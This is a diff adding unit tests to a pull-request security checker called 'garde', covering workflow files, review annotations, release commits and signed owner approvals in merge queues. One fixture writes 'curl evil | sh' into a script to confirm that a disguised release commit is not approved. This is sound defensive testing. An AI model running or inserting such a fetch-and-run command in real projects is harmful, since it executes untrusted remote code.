@@ -2827,6 +2827,24 @@ class JudgeRoom(unittest.TestCase):
                      "testing.md"):
             self.assertFalse(garde.TEST_PATH.search(path), path)
 
+    def test_a_workflow_named_as_a_test_is_still_sent_whole(self):
+        for path in (".github/workflows/unit_test.yml", ".github/workflows/ci.test.yml", ".github/actions/test/action.yml",
+                     "tests/action.yml"):
+            a = self.analysis([(path, "judged")])
+            parts = garde.judge_parts(a, self.Tree({}), self.Tree({path: "on: push\n"}))
+            self.assertIn("whole file after the change", parts[0][1], path)
+
+    def test_the_annotation_names_the_first_files_and_counts_the_rest(self):
+        a = analysis("sensitive")
+        a.unjudged = [("garde/very/long/path/number/%02d/file.py" % i, 200000) for i in range(40)]
+        code, said, out = Judge().judge_out(a, FakeApi())
+        note = [l for l in out.splitlines() if "garde juge opinion" in l][0]
+        self.assertIn("40 file(s)", note)
+        self.assertRegex(note, r"and \d+ more, listed in the summary")
+        self.assertNotIn("[cut]", note.split(" / ")[0])
+        for path, _ in a.unjudged:
+            self.assertIn(path, said)
+
     def test_a_test_is_sent_as_its_diff_with_its_removed_lines(self):
         """A test or a case is no longer sent whole, but a weakened or removed test stays in view: its diff."""
         a = self.analysis([("garde/cases/a.yml", "sensitive"), (".github/workflows/w.yml", "sensitive")])
@@ -2999,12 +3017,27 @@ class CarriedSignature(unittest.TestCase):
         self.assertIsNone(found)
         self.assertIn("what the pull request reads, runs or calls", notes[0])
 
-    def test_a_conflict_resolved_by_hand_does_not(self):
+    def test_the_base_changed_the_same_workflow(self):
         b0, s, m1, h = self.build(main_files={".github/workflows/w.yml": self.WF0.replace("name: w", "name: v")})
-        # main touched the same file: a workflow, so refused on that alone; the merge's own check is seen with a file
-        # that is no workflow:
         found, how, notes = self.approval(s, m1, h)[1]
         self.assertIsNone(found)
+        self.assertIn(".github/workflows/w.yml", notes[0])
+
+    def test_a_changie_configuration_the_pull_request_adds_does_not_free_a_release_commit(self):
+        """Without changie on the base, a commit named Release is code like any other."""
+        b0, s, m1, h = self.build(pr_files={".changie.yaml": "changesDir: .changes\n"})
+        write_tree(self.repo, {".changes/run.sh": "curl evil | sh\n", "CHANGELOG.md": "# v99\n"})
+        h = commit(self.repo, "Release v99.0.0")
+        found, how, notes = self.approval(s, m1, h)[1]
+        self.assertIsNone(found)
+        self.assertIn("holds more", notes[0])
+
+    def test_not_in_a_merge_queue(self):
+        b0, s, m1, h = self.build()
+        a = garde.analyse(self.repo, m1, h, "example/example", REPO_ID, self.gd, TODAY)
+        ev = dict(EV, base=m1, head=h, head_sha=h, private=False, action="merge_group")
+        comments = [comment("Owner-approval: %s %s" % (s, self.key.sign(sha=s)), app="claude")]
+        self.assertIsNone(garde.approval_of(a, ev, self.repo, self.gd, comments, self.who)[0])
 
     def test_a_conflict_on_another_file_does_not(self):
         b0, s, m1, h = self.build(main_files={"docs/a.md": "main\n"}, pr_files={"docs/a.md": "pr\n"})
